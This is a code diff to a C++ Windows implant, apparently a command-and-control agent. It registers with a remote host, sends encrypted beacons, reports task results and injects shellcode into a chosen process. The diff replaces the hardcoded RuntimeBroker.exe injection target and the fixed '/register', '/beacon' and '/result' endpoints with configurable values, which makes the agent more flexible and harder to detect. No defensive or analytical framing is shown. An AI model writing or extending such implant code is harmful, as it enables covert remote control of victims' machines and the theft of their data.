@@ -74,7 +74,7 @@ MyString RegisterAgent(TargetInfo &info, AgentConfig &cfg) {
     j[MyString("version")]         = info.WindowsVersion;
 
     MyString encrypted = encode_payload(j.dump());
-    MyString response  = HttpPost(cfg.HOST, L"/register", encrypted, cfg.PORT, true);
+    MyString response  = HttpPost(cfg.HOST, cfg.RegisterEndpoint, encrypted, cfg.PORT, true);
 
     if (response.empty()) return MyString("");
 
@@ -132,7 +132,7 @@ static bool TaskHandler(AgentConfig &cfg, const Json &task) {
             return false;
         }
 
-        MyWString path1 = L"C:\\Windows\\System32\\RuntimeBroker.exe";
+        MyWString path1 =  cfg.pathToInject;
         ThreadConfig* tcfg1 = new ThreadConfig();
         tcfg1->shellcode = &sc.shellcode;
         tcfg1->targetPath = &path1;
@@ -170,7 +170,7 @@ static bool TaskHandler(AgentConfig &cfg, const Json &task) {
             return false;
         }
  
-        MyWString path = L"C:\\Windows\\System32\\RuntimeBroker.exe";
+        MyWString path = cfg.pathToInject;
         ThreadConfig* tcfg = new ThreadConfig();
         tcfg->shellcode = &shellcode;
         tcfg->targetPath = &path;
@@ -195,7 +195,7 @@ bool sendBeacon(AgentConfig &cfg) {
     j[MyString("ts")]     = UnixTimeNow();
 
     MyString encrypted = encode_payload(j.dump());
-    MyString response  = HttpPost(cfg.HOST, L"/beacon", encrypted, cfg.PORT, true);
+    MyString response  = HttpPost(cfg.HOST, cfg.BeaconLoopEndpoint, encrypted, cfg.PORT, true);
     if (response.empty()) return false;
 
     MyString decrypted;
@@ -242,7 +242,7 @@ bool ReportResult(AgentConfig &cfg, const MyString &output) {
         return false;
     }
 
-    MyString response = HttpPost(cfg.HOST, L"/result", encrypted, cfg.PORT, true);
+    MyString response = HttpPost(cfg.HOST, cfg.ResultEndpoint, encrypted, cfg.PORT, true);
     if (response.empty()) return false;
 
     MyString decrypted;
